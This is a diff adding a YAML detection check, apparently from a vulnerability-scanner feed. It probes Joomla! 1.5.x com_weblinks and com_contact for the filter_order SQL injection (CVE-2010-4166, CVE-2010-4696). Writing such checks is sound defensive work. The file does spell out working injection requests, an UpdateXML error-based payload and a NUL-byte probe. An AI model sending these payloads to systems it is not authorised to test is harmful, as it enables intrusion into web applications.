@@ -1,0 +1,153 @@
+# Joomla! 1.5.x < 1.5.22 filter_order SQL injection — CVE-2010-4166, CVE-2010-4696
+#
+# The category views of com_weblinks (CVE-2010-4166) and com_contact (CVE-2010-4696)
+# put the `filter_order` request parameter straight into the ORDER BY clause of
+# the list query. Unauthenticated, no write: the probe injects an UpdateXML()
+# whose argument the database computes (191*7); a vulnerable build answers with
+# the MySQL XPATH error quoting the computed value, which is absent from the request.
+#
+# Improvements over the source NASL (gb_joomla_mult_sql_inj_vuln.nasl):
+#   * the NASL only sends a NUL byte and greps a PHP warning; this feed also
+#     proves injection with a database-computed marker (QoD 75) and keeps the
+#     NASL warning check as a QoD 70 fallback for MySQL 5.0 (no UpdateXML),
+#   * it also covers the com_contact sink (CVE-2010-4696), and the /joomla subdir
+#     without needing a separate product-detection NVT.
+#
+# The payload contains parentheses and commas, so it is sent verbatim over
+# HTTP/1.0 via tcp_connect and matched on resp.banner.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_joomla_mult_sql_inj_vuln.nasl
+# (GPL-2.0-only).
+uid: 3412fdac-e08a-46d1-9d99-1ce29a9c8dd0
+name: "Joomla! 1.5.x filter_order SQL injection in com_weblinks and com_contact"
+description: |
+  Requests the category view of the Joomla! com_weblinks and com_contact
+  components with an UpdateXML() expression in the `filter_order` parameter.
+  When the parameter is inserted unfiltered into the ORDER BY clause
+  (Joomla! 1.5.x before 1.5.22), the database error contains the value it
+  computed itself (1337 = 191*7), which the request never contains. If the
+  database has no UpdateXML(), a NUL byte in the parameter that makes the
+  page print a MySQL result-resource warning is accepted as a weaker signal.
+cves: [CVE-2010-4166, CVE-2010-4696]
+cvss: 7.5
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [joomla, joomla-core, sqli, com_weblinks, com_contact, openvas-migrated, web-abuse]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2010-4166"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2010-4696"
+  # OpenVAS/Greenbone NASL 2011/gb_joomla_mult_sql_inj_vuln.nasl (GPL-2.0-only)
+
+steps:
+  # One iteration per (install dir × component). The loop group is every step
+  # after this one; each iteration resets its own state first.
+  - id: reset-xp
+    action: set_var
+    var_name: xp_hit
+    var_value: false
+    loop:
+      over:
+        - {dir: "", comp: "weblinks", q: "option=com_weblinks&view=category&id=2:joomla-specific-links&limit=10&filter_order_Dir="}
+        - {dir: "", comp: "contact", q: "option=com_contact&view=category&catid=12&id=12&limit=10&filter_order_Dir="}
+        - {dir: "/joomla", comp: "weblinks", q: "option=com_weblinks&view=category&id=2:joomla-specific-links&limit=10&filter_order_Dir="}
+        - {dir: "/joomla", comp: "contact", q: "option=com_contact&view=category&catid=12&id=12&limit=10&filter_order_Dir="}
+      var: target
+
+  - id: reset-resp
+    action: set_var
+    var_name: xp_resp
+    var_value: {connected: false, banner: ""}
+
+  - id: reset-nul
+    action: set_var
+    var_name: nul_resp
+    var_value: {connected: false, banner: ""}
+
+  - id: xp-probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{target.dir}}/index.php?{{target.q}}&filter_order=updatexml(1,concat(0x7e,(select%20191*7),0x7e),1) HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: xp_resp
+
+  # The error quotes the computed 1337; the request only carries 191*7.
+  - id: xp-gate
+    action: match
+    source: xp_resp.banner
+    pattern: "XPATH syntax error: *(?:'|&#0?39;)~1337~"
+    on_match:
+      set_vars:
+        xp_hit: true
+
+  - id: xp-weblinks
+    action: match
+    source: xp_resp.banner
+    pattern: "XPATH syntax error: *(?:'|&#0?39;)~1337~"
+    condition: "xp_hit == true && target.comp == \"weblinks\""
+    on_match:
+      finding:
+        title: "Joomla! com_weblinks filter_order SQL injection (CVE-2010-4166)"
+        description: "The com_weblinks category view placed the filter_order parameter into its ORDER BY clause unfiltered: an injected UpdateXML() call made the database return an XPATH error quoting the value it computed (1337), which the request does not contain. This is the unauthenticated SQL injection of Joomla! 1.5.x before 1.5.22."
+        remediation: "Upgrade Joomla! to 1.5.22 or later."
+        cves: [CVE-2010-4166]
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{target.dir}}/index.php?{{target.q}}&filter_order=updatexml(1,concat(0x7e,(select 191*7),0x7e),1) returned the database-computed XPATH error ~1337~. Response: {{xp_resp.banner}}"
+
+  - id: xp-contact
+    action: match
+    source: xp_resp.banner
+    pattern: "XPATH syntax error: *(?:'|&#0?39;)~1337~"
+    condition: "xp_hit == true && target.comp == \"contact\""
+    on_match:
+      finding:
+        title: "Joomla! com_contact filter_order SQL injection (CVE-2010-4696)"
+        description: "The com_contact category view placed the filter_order parameter into its ORDER BY clause unfiltered: an injected UpdateXML() call made the database return an XPATH error quoting the value it computed (1337), which the request does not contain. This is the unauthenticated SQL injection of Joomla! 1.5.x before 1.5.22."
+        remediation: "Upgrade Joomla! to 1.5.22 or later."
+        cves: [CVE-2010-4696]
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{target.dir}}/index.php?{{target.q}}&filter_order=updatexml(1,concat(0x7e,(select 191*7),0x7e),1) returned the database-computed XPATH error ~1337~. Response: {{xp_resp.banner}}"
+
+  # Fallback for databases without UpdateXML(): the NASL's NUL byte.
+  - id: nul-probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{target.dir}}/index.php?{{target.q}}&filter_order=%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: nul_resp
+    condition: "xp_hit == false && xp_resp.connected == true"
+
+  - id: nul-weblinks
+    action: match
+    source: nul_resp.banner
+    pattern: "mysql_num_rows\\(\\): supplied argument is not a valid MySQL result resource"
+    condition: "xp_hit == false && nul_resp.connected == true && target.comp == \"weblinks\""
+    on_match:
+      finding:
+        title: "Joomla! com_weblinks filter_order SQL injection (CVE-2010-4166)"
+        description: "A NUL byte in the filter_order parameter of the com_weblinks category view broke the list query and the page printed a MySQL result-resource warning, showing the parameter reaches the SQL unfiltered (Joomla! 1.5.x before 1.5.22)."
+        remediation: "Upgrade Joomla! to 1.5.22 or later."
+        cves: [CVE-2010-4166]
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET {{target.dir}}/index.php?{{target.q}}&filter_order=%00 printed the MySQL result-resource warning. Response: {{nul_resp.banner}}"
+
+  - id: nul-contact
+    action: match
+    source: nul_resp.banner
+    pattern: "mysql_num_rows\\(\\): supplied argument is not a valid MySQL result resource"
+    condition: "xp_hit == false && nul_resp.connected == true && target.comp == \"contact\""
+    on_match:
+      finding:
+        title: "Joomla! com_contact filter_order SQL injection (CVE-2010-4696)"
+        description: "A NUL byte in the filter_order parameter of the com_contact category view broke the list query and the page printed a MySQL result-resource warning, showing the parameter reaches the SQL unfiltered (Joomla! 1.5.x before 1.5.22)."
+        remediation: "Upgrade Joomla! to 1.5.22 or later."
+        cves: [CVE-2010-4696]
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET {{target.dir}}/index.php?{{target.q}}&filter_order=%00 printed the MySQL result-resource warning. Response: {{nul_resp.banner}}"
